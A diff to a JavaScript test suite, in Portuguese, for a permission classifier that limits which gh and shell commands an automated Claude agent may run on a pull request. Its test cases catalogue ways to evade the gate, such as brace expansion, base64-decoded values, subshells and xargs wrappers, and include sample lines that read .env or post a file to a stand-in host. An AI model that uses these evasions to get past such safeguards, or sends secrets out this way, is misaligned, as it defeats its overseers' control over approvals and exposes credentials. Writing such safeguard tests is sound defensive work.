@@ -18,9 +18,9 @@ const CASOS = [
   ["gh api graphql -f query='query { viewer { login } }'", 'passa'],
   [heredoc('{"body":"x","comments":[]}'), 'passa'],
   ['gh api -X POST repos/AcmeLabs/repo-travado/pulls/530/reviews -f body=x', 'passa'],
-  [`gh api -X POST ${REVIEWS} -f event=COMMENT`, 'pedir'],
+  [`gh api -X POST ${REVIEWS} -f event=COMMENT`, 'negar'],
   [heredoc('{"event":"APPROVE"}'), 'negar'],
-  ['gh api -X POST repos/AcmeLabs/repo-travado/pulls/530/reviews/9/events -f event=COMMENT', 'pedir'],
+  ['gh api -X POST repos/AcmeLabs/repo-travado/pulls/530/reviews/9/events -f event=COMMENT', 'negar'],
   ['gh api -X POST repos/AcmeLabs/repo-travado/pulls/531/reviews -f body=x', 'pedir'],
   ['gh api -X POST repos/AcmeLabs/outro/pulls/530/reviews -f body=x', 'pedir'],
   ['gh api repos/AcmeLabs/repo-travado/issues/530/comments -f body=oi', 'pedir'],
@@ -28,7 +28,7 @@ const CASOS = [
   ['gh pr comment 530 --body oi', 'pedir'],
   ['gh pr merge 530', 'negar'],
   ['gh pr close 530', 'pedir'],
-  ["gh api graphql -f query='mutation { submitPullRequestReview }'", 'pedir'],
+  ["gh api graphql -f query='mutation { submitPullRequestReview }'", 'negar'],
   ['curl -X POST https://exemplo.com -d @x', 'pedir'],
   ['bash -c "curl https://exemplo.com"', 'pedir'],
   ['echo $(gh pr merge 530)', 'negar'],
@@ -49,7 +49,7 @@ test('sem alvo, criar review pede', () => {
   assert.equal(classificar(heredoc('{"body":"x"}'), null).decisao, 'pedir');
 });
 
-test('A8 + rodada 1 da 3.3: event que não é COMMENT nega, COMMENT pede; a palavra event no texto do review passa', () => confere([
+test('A8 + rodadas 1 e 2 da 3.3: event no POST de review nega, inclusive COMMENT; a palavra event no texto do review passa', () => confere([
   [`gh api -X POST ${REVIEWS} -F 'event=APPROVE'`, 'negar'],
   [`gh api -X POST ${REVIEWS} -F "event=REQUEST_CHANGES"`, 'negar'],
   [`gh api -X POST ${REVIEWS} -f ev""ent=APPROVE`, 'negar'],
@@ -59,11 +59,11 @@ test('A8 + rodada 1 da 3.3: event que não é COMMENT nega, COMMENT pede; a pala
   [`gh api -X POST ${REVIEWS} -if event=APPROVE`, 'negar'],
   [`gh api -X POST ${REVIEWS} -f body=x -f Event=APPROVE`, 'negar'],
   [heredoc('{"event":"APPROVE"}'), 'negar'],
-  [heredoc('{"body":"x","event":"COMMENT"}'), 'pedir'],
+  [heredoc('{"body":"x","event":"COMMENT"}'), 'negar'],
   [heredoc('{"body":"x","\\u0065vent":"APPROVE"}'), 'negar'],
   [heredoc('{"body":"x","comments":[{"path":"a","line":1,"body":"y","event":"APPROVE"}]}'), 'negar'],
   [heredoc('{"body":"x","__proto__":{"event":"APPROVE"}}'), 'negar'],
-  [heredoc('{"body":"x"'), 'pedir'],
+  [heredoc('{"body":"x"'), 'negar'],
   [heredoc('{"body":"x"} {"event":"APPROVE"}'), 'negar'],
   [heredoc('["event"]'), 'pedir'],
   [heredoc('{"body":"x","position":3}'), 'pedir'],
@@ -92,23 +92,25 @@ test('A8: formas do método no review pendente', () => confere([
 
 test('A8: o corpo do review pendente tem de ser exatamente o heredoc citado', () => confere([
   // heredoc sem aspas expande $(...) e variáveis
-  [heredoc('{"body":"x"}', 'EOF'), 'pedir'],
-  [heredoc('{"body":"$(cat .env)"}', 'EOF'), 'pedir'],
+  [heredoc('{"body":"x"}', 'EOF'), 'negar'],
+  [heredoc('{"body":"$(cat .env)"}', 'EOF'), 'negar'],
   [heredoc('{"body":"x"}', '"EOF"'), 'passa'],
   [`gh api -X POST ${REVIEWS} --input -<<'EOF'\n{"body":"x"}\nEOF`, 'passa'],
   [`gh api -X POST ${REVIEWS} --input=- << 'EOF'\n{"body":"x"}\nEOF`, 'passa'],
   [heredoc('{"body":"x"}', '\\EOF'), 'passa'],
   [`gh api -X POST ${REVIEWS} --input - <<-'EOF'\n\t{"body":"x"}\n\tEOF`, 'passa'],
   // corpo por pipe ou arquivo: não dá para ler
-  [`cat corpo.json | gh api -X POST ${REVIEWS} --input -`, 'pedir'],
-  [`gh api -X POST ${REVIEWS} --input - < corpo.json`, 'pedir'],
-  [`gh api -X POST ${REVIEWS} --input -`, 'pedir'],
-  [`gh api -X POST ${REVIEWS} --input - <<< '{"body":"x"}'`, 'pedir'],
-  [`gh api -X POST ${REVIEWS} --input - 3<<'EOF'\n{"body":"x"}\nEOF`, 'pedir'],
+  [`cat corpo.json | gh api -X POST ${REVIEWS} --input -`, 'negar'],
+  [`gh api -X POST ${REVIEWS} --input - < corpo.json`, 'negar'],
+  [`gh api -X POST ${REVIEWS} --input -`, 'negar'],
+  [`gh api -X POST ${REVIEWS} --input - <<< '{"body":"x"}'`, 'negar'],
+  [`gh api -X POST ${REVIEWS} --input - 3<<'EOF'\n{"body":"x"}\nEOF`, 'negar'],
   // --input junto de -f manda o campo como query string
   [`gh api -X POST ${REVIEWS} --input - -f event=APPROVE <<'EOF'\n{"body":"x"}\nEOF`, 'negar'],
   // -F com @ lê arquivo para o corpo
-  [`gh api -X POST ${REVIEWS} -F body=@notas.txt`, 'pedir'],
+  [`gh api -X POST ${REVIEWS} -F body=@notas.txt`, 'negar'],
+  // -f não lê arquivo: @ no texto é menção
+  [`gh api -X POST ${REVIEWS} -f 'body=thanks @ana'`, 'passa'],
   // cabeçalho, host e endpoint com query
   [`gh api -X POST ${REVIEWS} -H 'X-HTTP-Method-Override: PUT' -f body=x`, 'pedir'],
   [`gh api -X POST ${REVIEWS} --hostname exemplo.com -f body=x`, 'pedir'],
@@ -120,11 +122,11 @@ test('A8: o corpo do review pendente tem de ser exatamente o heredoc citado', ()
   [`gh api -X POST ${REVIEWS}`, 'pedir'],
   // chaves e curinga fora de aspas: o bash troca a palavra antes do gh ver (--field={body=x,event=APPROVE} vira dois campos)
   [`gh api -X POST ${REVIEWS} -f body=x --field={body=y,event=APPROVE}`, 'negar'],
-  [`gh api -X POST ${REVIEWS} -f body=x*`, 'pedir'],
+  [`gh api -X POST ${REVIEWS} -f body=x*`, 'negar'],
   [`gh api -X POST ${REVIEWS} -f 'body=x*'`, 'passa'],
   // variável no comando
-  [`gh api -X POST ${REVIEWS} -f body="$X"`, 'pedir'],
-  [`gh api -X POST ${REVIEWS} -f "$CAMPO"`, 'pedir'],
+  [`gh api -X POST ${REVIEWS} -f body="$X"`, 'negar'],
+  [`gh api -X POST ${REVIEWS} -f "$CAMPO"`, 'negar'],
 ]));
 
 test('A8: o heredoc acaba onde o bash acaba; o que vem depois é comando', () => confere([
@@ -320,8 +322,8 @@ test('A9: atalhos do atacante pedem', () => confere([
   // variáveis e binário por caminho
   ['X=1 ls', 'pedir'],
   ['GH_HOST=exemplo.com gh pr view 1', 'pedir'],
-  ['gh $X', 'pedir'],
-  ['gh pr $ACAO 530', 'pedir'],
+  ['gh $X', 'negar'],
+  ['gh pr $ACAO 530', 'negar'],
   ['/usr/bin/gh pr view 530', 'pedir'],
   ['/bin/ls', 'pedir'],
   // gh fora da lista
@@ -330,7 +332,7 @@ test('A9: atalhos do atacante pedem', () => confere([
   ['gh pr ready 530', 'pedir'],
   ['gh issue comment 1 --body x', 'pedir'],
   ['gh repo clone a/b', 'pedir'],
-  ['gh alias set x "pr merge"', 'pedir'],
+  ['gh alias set x "pr merge"', 'negar'],
   ['gh extension install a/b', 'pedir'],
   ['gh run download 1', 'pedir'],
   ['gh workflow run x', 'pedir'],
@@ -357,8 +359,8 @@ test('A9: atalhos do atacante pedem', () => confere([
   ["gh api graphql -f query='mutation{addComment(input:{}){clientMutationId}}'", 'pedir'],
   ["gh api graphql -f query='Mutation { x }'", 'pedir'],
   ["gh api graphql -f query='subscription { x }'", 'pedir'],
-  ['gh api graphql -F query=@q.graphql', 'pedir'],
-  ["gh api graphql --input - <<'EOF'\n{\"query\":\"query{viewer{login}}\"}\nEOF", 'pedir'],
+  ['gh api graphql -F query=@q.graphql', 'negar'],
+  ["gh api graphql --input - <<'EOF'\n{\"query\":\"query{viewer{login}}\"}\nEOF", 'negar'],
   ["gh api /graphql -f query='mutation { x }'", 'pedir'],
   // arquivos sensíveis e caminhos com curinga para fora
   ['cat .env', 'pedir'],
@@ -449,11 +451,11 @@ test('rodada 1 (revisão): ataques comprovados viram pedir ou negar', () => {
   const ctx = { pastas, cwd: '/srv/rotina/base' };
   const com = (casos) => { for (const [cmd, esperado] of casos) assert.equal(classificar(cmd, alvo, ctx).decisao, esperado, cmd); };
   com([
-    // C1: chaves no gh viram endpoint e método antes de o gh ver
-    ['gh api {repos/AcmeLabs/repo-travado/pulls/530/merge,-XPUT}', 'pedir'],
-    ['gh api {-XPUT,repos/AcmeLabs/repo-travado/pulls/530/merge}', 'pedir'],
-    ['gh api {-XDELETE,repos/AcmeLabs/repo-travado}', 'pedir'],
-    ['gh api {repos/AcmeLabs/repo-travado/issues/530/comments,-fbody=pwned}', 'pedir'],
+    // C1: chaves no gh viram endpoint e método antes de o gh ver (rodada 2 da 3.3: no gh api nega, pode ser /events)
+    ['gh api {repos/AcmeLabs/repo-travado/pulls/530/merge,-XPUT}', 'negar'],
+    ['gh api {-XPUT,repos/AcmeLabs/repo-travado/pulls/530/merge}', 'negar'],
+    ['gh api {-XDELETE,repos/AcmeLabs/repo-travado}', 'negar'],
+    ['gh api {repos/AcmeLabs/repo-travado/issues/530/comments,-fbody=pwned}', 'negar'],
     ['gh pr view 530 {--web,}', 'pedir'],
     ['gh pr view 53?', 'pedir'],
     ['gh pr view ~/x', 'pedir'],
@@ -658,7 +660,7 @@ test('rodada 3 (re-revisão 2): opção curta em grupo ou com valor colado no gh
 
 test('devolve motivo e ação para o cartão', () => {
   const r = classificar('gh pr review 530 --comment -b oi', alvo);
-  assert.equal(r.decisao, 'pedir');
+  assert.equal(r.decisao, 'negar');
   assert.equal(r.acao, 'enviar o review');
   assert.ok(r.motivo.length > 0);
   assert.equal(classificar('gh pr comment 530 --body oi', alvo).acao, 'comentar na PR');
@@ -685,7 +687,7 @@ test('entrada estranha não derruba: pede', () => {
   assert.equal(classificar(`gh api -X POST ${REVIEWS} -f body=x`, { slug: 'AcmeLabs/repo-travado', numero: '530' }).decisao, 'pedir');
 });
 
-test('rodada 1 da 3.3: APPROVE e REQUEST_CHANGES negam em toda forma; COMMENT pede', () => {
+test('rodadas 1 e 2 da 3.3: APPROVE e REQUEST_CHANGES negam em toda forma; COMMENT no envio também nega', () => {
   const EVENTS = `${REVIEWS}/9/events`;
   confere([
     // -f/-F
@@ -693,13 +695,13 @@ test('rodada 1 da 3.3: APPROVE e REQUEST_CHANGES negam em toda forma; COMMENT pe
     [`gh api -X POST ${EVENTS} -F event=REQUEST_CHANGES`, 'negar'],
     [`gh api -X POST ${EVENTS} -f 'event= approve '`, 'negar'],
     [`gh api -X POST ${EVENTS} -F event=@escolha.txt`, 'negar'],
-    [`gh api -X POST ${EVENTS} -f event=COMMENT`, 'pedir'],
-    [`gh api -X POST ${EVENTS} -f event=comment -f body=x`, 'pedir'],
+    [`gh api -X POST ${EVENTS} -f event=COMMENT`, 'negar'],
+    [`gh api -X POST ${EVENTS} -f event=comment -f body=x`, 'negar'],
     // JSON pelo heredoc, inclusive com fuga
     [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"event":"APPROVE"}\nEOF`, 'negar'],
     [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"\\u0065vent":"REQUEST_CHANGES"}\nEOF`, 'negar'],
     [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"event":"\\u0041PPROVE"}\nEOF`, 'negar'],
-    [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"event":"COMMENT"}\nEOF`, 'pedir'],
+    [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"event":"COMMENT"}\nEOF`, 'negar'],
     [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"event":"APPRO` + `VE"\nEOF`, 'negar'],
     // o valor em minúsculas (a busca no texto é só em maiúsculas): a leitura do JSON e da query pega
     [`gh api -X POST ${EVENTS} --input - <<'EOF'\n{"body":"x","event":"approve"}\nEOF`, 'negar'],
@@ -710,11 +712,11 @@ test('rodada 1 da 3.3: APPROVE e REQUEST_CHANGES negam em toda forma; COMMENT pe
     // query string
     [`gh api -X POST ${EVENTS}?event=APPROVE`, 'negar'],
     [`gh api -X POST '${REVIEWS}?body=x&%65vent=REQUEST_CHANGES'`, 'negar'],
-    [`gh api -X POST '${EVENTS}?event=COMMENT'`, 'pedir'],
+    [`gh api -X POST '${EVENTS}?event=COMMENT'`, 'negar'],
     // GraphQL
     [`gh api graphql -f query='mutation { submitPullRequestReview(input: {pullRequestReviewId: "x", event: APPROVE}) { clientMutationId } }'`, 'negar'],
     [`gh api graphql -f query='mutation($e: PullRequestReviewEvent!) { addPullRequestReview(input: {pullRequestId: "x", event: $e}) { clientMutationId } }' -f e=REQUEST_CHANGES`, 'negar'],
-    [`gh api graphql -f query='mutation { submitPullRequestReview(input: {pullRequestReviewId: "x", event: COMMENT}) { clientMutationId } }'`, 'pedir'],
+    [`gh api graphql -f query='mutation { submitPullRequestReview(input: {pullRequestReviewId: "x", event: COMMENT}) { clientMutationId } }'`, 'negar'],
     // gh pr review
     ['gh pr review 530 --approve', 'negar'],
     ['gh pr review 530 -a', 'negar'],
@@ -722,17 +724,163 @@ test('rodada 1 da 3.3: APPROVE e REQUEST_CHANGES negam em toda forma; COMMENT pe
     ['gh pr review 530 --request-changes --body x', 'negar'],
     ['gh pr review 530 -cr', 'negar'],
     ['gh pr -R AcmeLabs/repo-travado review 530 --approve', 'negar'],
-    ['gh pr review 530 --comment -b "approve after the fix"', 'pedir'],
-    ['gh pr review 530 -b -a', 'pedir'],
+    ['gh pr review 530 --comment -b "approve after the fix"', 'negar'],
+    ['gh pr review 530 -b -a', 'negar'],
     // sem alvo também nega
   ]);
   assert.equal(classificar('gh pr review 1 --approve', null).decisao, 'negar');
   const r = classificar(`gh api -X POST ${REVIEWS} -f event=APPROVE`, alvo);
-  assert.equal(r.acao, 'aprovar a PR ou pedir mudanças');
+  assert.equal(r.acao, 'enviar o review');
   assert.match(r.motivo, /dono/);
   // o review pendente que passa continua passando, mesmo falando de approve no texto
   assert.equal(classificar(heredoc('{"body":"I would approve once the null check is in.","comments":[]}'), alvo).decisao, 'passa');
   assert.equal(classificar(`gh api -X POST ${REVIEWS} -f body='approve later'`, alvo).decisao, 'passa');
   // leitura com a palavra no filtro não é escrita
   assert.equal(classificar(`gh pr view 530 --json reviews --jq '.reviews[] | select(.state == "APPROVED")'`, alvo).decisao, 'passa');
+});
+
+// Rodada 2 da 3.3 (N1): reviews por lista de permitidos. O claude da rotina só cria o pendente; quem envia é o servidor.
+test('rodada 2 da 3.3: envio, gh pr review, mutation de review, GraphQL ilegível e gh alias negam em toda forma', () => {
+  const EVENTS = `${REVIEWS}/9/events`;
+  const casos = [
+    // /events: qualquer event, legível ou não, e caminhos tortos
+    `gh api -X POST ${EVENTS} -f event=COMMENT -f body=x`,
+    `gh api -X POST ${EVENTS}`,
+    `gh api -X POST ${REVIEWS}/9//events -f event=COMMENT`,
+    `gh api -X POST ${REVIEWS}/9/./events -f event=COMMENT`,
+    `gh api -X POST repos/AcmeLabs/repo-travado/pulls/530/reviews%2F9%2Fevents -f event=COMMENT`,
+    `gh api -X POST repositories/1/pulls/530/reviews/9/events -f event=COMMENT`,
+    `cat /srv/cabeca/arquivos/x.json | gh api -X POST ${EVENTS} --input -`,
+    `gh api -X POST ${EVENTS} --input - < x.json`,
+    `gh api -X POST ${EVENTS} --input - <<< '{"event":"approve"}'`,
+    `gh api -X POST ${EVENTS} -f event=$(echo QVBQUk9WRQ== | base64 -d)`,
+    `gh api -X POST ${EVENTS} -f event=$(rev <<< EVORPPA)`,
+    `gh api -X POST ${EVENTS} -f event=$(echo approve | tr a-z A-Z)`,
+    `gh api -X POST ${EVENTS} -f event=$(cat x)`,
+    `jq -n '{event:("APP"+"ROVE")}' | gh api -X POST ${EVENTS} --input -`,
+    `timeout 5 gh api -X POST ${EVENTS} -f event=COMMENT`,
+    // outras escritas no review já criado: dismissals, edição, apagar
+    `gh api -X PUT ${REVIEWS}/9/dismissals -f message=x`,
+    `gh api -X PUT ${REVIEWS}/9 -f body=x`,
+    `gh api -X DELETE ${REVIEWS}/9`,
+    // POST em /reviews com corpo que não dá para ler, ou com event
+    `cat /srv/cabeca/arquivos/x.json | gh api -X POST ${REVIEWS} --input -`,
+    `gh api -X POST ${REVIEWS} --input - < x.json`,
+    `gh api -X POST ${REVIEWS} --input - <<< '{"body":"x","event":"approve"}'`,
+    `gh api -X POST ${REVIEWS} --input - 0< x.json`,
+    // heredoc e < no mesmo comando: o bash dá ao gh o arquivo, que vem depois
+    `gh api -X POST ${REVIEWS} --input - <<'EOF' < x.json\n{"body":"x"}\nEOF`,
+    `echo x | gh api -X POST ${REVIEWS} -f body=x`,
+    // subshell: nem o leitor nem o esqueleto leem, só a regex no texto cru
+    '( gh pr review 530 -a )',
+    `( gh api -X POST ${EVENTS} -f event=COMMENT )`,
+    "( gh api graphql -f query='mutation { submitPullRequestReview(input: {}) { clientMutationId } }' )",
+    `gh api -X POST ${REVIEWS} -f body=x -f event=$(cat x)`,
+    `gh api -X POST ${REVIEWS} -f event=COMMENT -f body=x`,
+    `gh api -X POST ${REVIEWS} -f 'event[]=APPROVE'`,
+    `gh api -X POST ${REVIEWS} -f 'comments[][event]=APPROVE'`,
+    `gh api -X POST '${REVIEWS}?event[]=APPROVE' -f body=x`,
+    `gh api -X POST '${REVIEWS}?x=1' -f body=x`,
+    heredoc('{"body":"x","EVENT":"COMMENT"}'),
+    heredoc('{"body":"x","event\\u0000":"APPROVE"}'),
+    heredoc('{"body":"x"}\n{"event":"APPROVE"}'),
+    `jq -n '{body:"x"}' | gh api -X POST ${REVIEWS} --input -`,
+    // dois heredocs no mesmo comando: o bash dá ao gh o último
+    `gh api -X POST ${REVIEWS} --input - <<'EOF' <<'FIM'\n{"body":"x"}\nEOF\n{"event":"APPROVE"}\nFIM`,
+    `gh api -X POST ${REVIEWS} -f event=$(cat x) -f body=x`,
+    `gh api -X POST -f event=\`cat x\` ${REVIEWS}`,
+    `gh api -X POST ${REVIEWS} --input <(cat x.json)`,
+    'gh pr $(printf revie; printf w) 530 -a',
+    `gh api -X POST ${REVIEWS} --input "$CORPO"`,
+    `gh api $X`,
+    `gh api -X POST $EP -f body=x`,
+    `gh api -X "$M" ${REVIEWS} -f body=x`,
+    // opção que o leitor não conhece antes do resto
+    `gh api --verbose -X POST ${REVIEWS} -f event=APPROVE`,
+    `gh -R AcmeLabs/repo-travado api -X POST ${REVIEWS} -f event=COMMENT`,
+    // gh pr review atrás de qualquer embrulho, e com a ação escondida
+    'command gh pr review 530 --approve',
+    'nohup gh pr review 530 --approve',
+    'timeout 5 gh pr review 530 -a',
+    'xargs gh pr review -a < n.txt',
+    'ionice -c3 gh pr review 530 -a',
+    'bash -c "gh pr review 530 -a"',
+    "sh -c 'gh pr review 530 --comment -b x'",
+    'echo $(gh pr review 530 -a)',
+    'gh pr review 530 --appr',
+    'gh pr re""view 530 -a',
+    'gh pr re\\\nview 530 -a',
+    'gh pr rev{iew,} 530 -a',
+    'gh pr "$ACAO" 530 -a',
+    'gh "$A" "$B" 530 -a',
+    'echo 530 | xargs gh pr',
+    'echo pr review 530 -a | xargs gh',
+    'echo 1 | xargs gh api',
+    'find . -name x -exec gh pr {} \;',
+    // GraphQL: mutation de review, legível ou não, e consulta que não dá para ler
+    "gh api graphql -f query='mutation { addPullRequestReview(input: {pullRequestId: \"x\"}) { clientMutationId } }'",
+    "gh api graphql -f query='mutation { addPullRequestReviewComment(input: {body: \"x\"}) { clientMutationId } }'",
+    "gh api graphql -f query='mutation { addPullRequestReviewThread(input: {body: \"x\"}) { clientMutationId } }'",
+    "gh api graphql -f query='mutation { dismissPullRequestReview(input: {message: \"x\"}) { clientMutationId } }'",
+    "gh api /graphql -f query='mutation { x: submitPullRequestReview(input: {}) { clientMutationId } }'",
+    "gh api https://api.github.com/graphql -f query='mutation { submitPullRequestReview(input: {}) { clientMutationId } }'",
+    "gh api graphql/ -F query=@q.txt",
+    "gh api graphql -f query='mutation($e: PullRequestReviewEvent!) { x(e: $e) }' -F e=@e.txt",
+    "gh api graphql -f query='mutation($e: PullRequestReviewEvent!) { x(e: $e) }' -f e=\"$E\"",
+    'gh api graphql -f query="$Q"',
+    "gh api graphql --input - <<'EOF'\n{\"query\":\"mutation { submitPullRequestReview }\"}\nEOF",
+    "gh api graphql --input q.json",
+    // gh alias em qualquer forma
+    "gh alias set ap 'pr review --approve'",
+    'gh alias list',
+    'gh alias import a.yml',
+    'command gh alias set ap x',
+    'gh --help alias',
+    'xargs gh alias set < a.txt',
+  ];
+  for (const cmd of casos) {
+    const r = classificar(cmd, alvo);
+    assert.equal(r.decisao, 'negar', cmd);
+  }
+  // sem alvo também nega
+  assert.equal(classificar(`gh api -X POST ${EVENTS} -f event=COMMENT`, null).decisao, 'negar');
+  const r = classificar(`gh api -X POST ${EVENTS} -f event=COMMENT`, alvo);
+  assert.equal(r.acao, 'enviar o review');
+  assert.match(r.motivo, /pendente/);
+});
+
+test('rodada 2 da 3.3: o pendente certo continua passando', () => confere([
+  [heredoc('{"commit_id":"abc","body":"Looks fine.","comments":[{"path":"src/a.ts","line":3,"side":"RIGHT","body":"The event handler leaks."}]}'), 'passa'],
+  [heredoc('{"body":"x"}', '"EOF"'), 'passa'],
+  [`gh api -X POST ${REVIEWS} --input - <<-'EOF'\n\t{"body":"x"}\n\tEOF`, 'passa'],
+  [`gh api -X POST ${REVIEWS} -f commit_id=abc -f body=x -f 'comments[][path]=a.ts' -F 'comments[][line]=3' -f 'comments[][side]=RIGHT' -f 'comments[][body]=y'`, 'passa'],
+  [`gh api -X POST ${REVIEWS} -f body='this event handler leaks'`, 'passa'],
+  // o corpo fala de reviews/9/events e de mutation: é dado, saiu do texto
+  [heredoc('{"body":"Calls reviews/9/events and runs mutation { submitPullRequestReview }; gh pr review is mentioned."}'), 'passa'],
+  // o mesmo comando seguido de leitura
+  [`${heredoc('{"body":"x"}')}\ngh pr view 530 --repo AcmeLabs/repo-travado`, 'passa'],
+]));
+
+test('rodada 2 da 3.3 (N2): leitura com APPROVE, reviews ou PullRequestReview no texto passa', () => confere([
+  ['gh api repos/AcmeLabs/repo-travado/contents/docs/APPROVE.md', 'passa'],
+  ['gh api -X GET repos/AcmeLabs/repo-travado/contents/docs/APPROVE.md', 'passa'],
+  ['gh api repos/AcmeLabs/repo-travado/pulls/530/reviews', 'passa'],
+  [`gh api repos/AcmeLabs/repo-travado/pulls/530/reviews --jq '.[] | select(.state == "APPROVED")'`, 'passa'],
+  ['gh api repos/AcmeLabs/repo-travado/pulls/530/reviews/9/comments', 'passa'],
+  ["gh api graphql -f query='query { repository(owner: \"AcmeLabs\", name: \"repo-travado\") { pullRequest(number: 530) { reviews(states: APPROVED, first: 5) { nodes { state } } } } }'", 'passa'],
+  ["gh api graphql -f query='query { node(id: \"x\") { ... on PullRequestReview { state } } }'", 'passa'],
+  ["gh api graphql -f query='query { viewer { login } }' --jq '.data | select(.x == \"REQUEST_CHANGES\")'", 'passa'],
+  [`gh pr view 530 --json reviews,reviewDecision --jq '.reviews[] | select(.state == "APPROVED")'`, 'passa'],
+  ['gh pr view 530 --repo AcmeLabs/repo-travado --comments', 'passa'],
+  ['gh pr view 530 --json reviews --jq .reviews', 'passa'],
+  ['gh search prs --review approved --repo AcmeLabs/repo-travado', 'passa'],
+  ['grep -rn APPROVE src', 'passa'],
+  // gh como termo de busca, não como programa
+  ['grep -rn gh src', 'passa'],
+  ['find . -name gh', 'passa'],
+  ['grep -rn "gh pr view" docs', 'passa'],
+]));
+
+test('rodada 2 da 3.3: gh como argumento de outro programa não nega', () => {
+  for (const cmd of ['git ls-files | xargs grep -l gh', 'xargs -n 1 grep -c gh < lista.txt']) assert.notEqual(classificar(cmd, alvo).decisao, 'negar', cmd);
 });
